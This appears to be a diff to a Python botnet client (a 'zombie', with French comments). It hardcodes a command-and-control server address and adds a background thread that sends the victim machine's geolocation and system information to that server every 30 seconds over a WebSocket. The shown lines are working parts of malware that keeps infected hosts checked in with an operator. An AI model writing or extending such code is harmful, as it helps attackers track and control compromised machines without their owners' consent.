@@ -5,25 +5,17 @@ import json
 import threading
 import subprocess
 import logging
-import configparser
 from websocket import create_connection, WebSocket
 import geocoder
 import uuid
 
-# Chargement de la configuration
-config = configparser.ConfigParser()
-config.read('import.properties')
-
 # Configuration du serveur
-SERVER_URL = config['DEFAULT'].get('SERVER_URL')
+SERVER_URL = "http://172.20.10.2:8000"
 ZOMBIE_ID = f"zombie-{uuid.uuid4().hex[:6]}"
-WEBSOCKET_URL = config['DEFAULT'].get('WEBSOCKET_URL')
+WEBSOCKET_URL = f"ws://172.20.10.2:8000/ws/{ZOMBIE_ID}"
 
 # Configuration des logs
 logging.basicConfig(level=logging.INFO, format="%(asctime)s - %(levelname)s - %(message)s")
-
-logging.info(f"SERVER_URL: {SERVER_URL}")
-logging.info(f"WEBSOCKET_URL: {WEBSOCKET_URL}")
 
 def get_check_in_info():
     """Récupère les informations de géolocalisation et système pour le check-in."""
@@ -107,6 +99,19 @@ def start_websocket():
             ws = create_connection(WEBSOCKET_URL)
             ws.send(f"check_in:{json.dumps(get_check_in_info())}")
             logging.info(f"Connecté au serveur WebSocket en tant que {ZOMBIE_ID}")
+
+            # Envoi périodique de check-in pour maintenir last_seen à jour
+            def send_periodic_check_in():
+                while True:
+                    try:
+                        ws.send(f"check_in:{json.dumps(get_check_in_info())}")
+                    except WebSocket.ConnectionClosed:
+                        break
+                    time.sleep(30)
+
+            # Lancer un thread pour envoyer régulièrement des check-ins
+            check_in_thread = threading.Thread(target=send_periodic_check_in, daemon=True)
+            check_in_thread.start()
 
             while True:
                 try:
